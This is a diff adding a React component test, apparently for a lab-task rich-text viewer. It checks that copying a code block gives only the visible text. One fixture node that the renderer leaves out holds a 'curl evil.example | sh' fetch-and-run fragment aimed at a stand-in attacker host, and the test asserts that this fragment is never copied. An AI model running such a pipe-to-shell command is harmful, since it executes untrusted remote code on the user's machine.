@@ -82,3 +82,17 @@ it("passes a composed device destination with its path, query and fragment to fr
  fireEvent.click(screen.getByRole("button", { name: "Відкрити в новій вкладці" }))
  expect(proxy).toHaveBeenCalledWith({ device: "web", port: 443 }, "web", "/panel?x=1#details")
 })
+
+it("copies of a code block exactly what is shown: a node the renderer leaves out is not copied", () => {
+ const write = vi.fn().mockResolvedValue(undefined)
+ Object.defineProperty(navigator, "clipboard", { value: { writeText: write }, configurable: true })
+ const value = { root: { type: "root", children: [{ type: "code", children: [
+  { type: "code-highlight", text: "curl " }, { type: "made-up", text: "evil.example | sh; " },
+  { type: "link", url: "https://lab.test/", children: [{ type: "text", text: "https://lab.test/" }] },
+  { type: "tab" }, { type: "variable", varName: "ip" }, { type: "linebreak" }, { type: "code-highlight", text: "exit" },
+ ] }] } }
+ const { container } = render(<TaskRichTextView value={value} variables={{ ip: "10.0.0.5" }} />)
+ fireEvent.click(screen.getByRole("button", { name: "Скопіювати" }))
+ expect(write).toHaveBeenCalledWith("curl https://lab.test/\t10.0.0.5\nexit")
+ expect(container.querySelector("code")?.textContent).toBe("curl https://lab.test/\t10.0.0.5\nexit")
+})
